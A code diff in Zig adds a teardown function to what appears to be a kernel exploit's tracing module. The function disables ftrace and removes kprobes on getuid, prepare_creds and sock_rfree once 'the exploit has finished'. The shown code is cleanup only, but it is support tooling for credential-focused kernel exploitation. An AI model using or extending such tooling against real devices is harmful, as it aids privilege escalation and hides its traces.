@@ -307,6 +307,34 @@ pub fn rearm() void {
     util.writeFile(TR ++ "/tracing_on", "1") catch {};
 }
 
+/// Final teardown: stop tracing, disable both possible event groups, remove
+/// all four probes and shrink the ring buffer.  Leaving `tracing_on=1` with
+/// `getuid`/`prepare_creds`/`sock_rfree` kprobes armed makes the kernel write
+/// trace records system-wide long after the exploit has finished, which shows
+/// up as idle battery drain.  Best-effort; must never fail or block cleanup.
+pub fn cleanup() void {
+    util.writeFile(TR ++ "/tracing_on", "0") catch {};
+    // The probes live in `o3pe` normally, or `irq` when the dedicated group
+    // could not be enabled; clean both so no leftovers survive.
+    for ([_][]const u8{ "o3pe", "irq" }) |g| {
+        var pbuf: [128]u8 = undefined;
+        if (util.bufPrintZ(&pbuf, TR ++ "/events/{s}/enable", .{g})) |path| {
+            util.writeFile(path, "0") catch {};
+        } else |_| {}
+    }
+    const kp = TR ++ "/kprobe_events";
+    for ([_][]const u8{ "o3pe", "irq" }) |g| {
+        for ([_][]const u8{ "u6", "pcr", "pco", "sr" }) |e| {
+            var lbuf: [64]u8 = undefined;
+            if (util.bufPrintZ(&lbuf, "-:{s}/{s}\n", .{ g, e })) |line| {
+                util.writeAppend(kp, line) catch {};
+            } else |_| {}
+        }
+    }
+    util.writeFile(TR ++ "/buffer_size_kb", "1") catch {};
+    util.writeFile(TR ++ "/trace", "\n") catch {};
+}
+
 /// Drain all per-CPU raw trace buffers into `d` (non-blocking).
 pub fn drain(d: *Drain) void {
     d.reset();
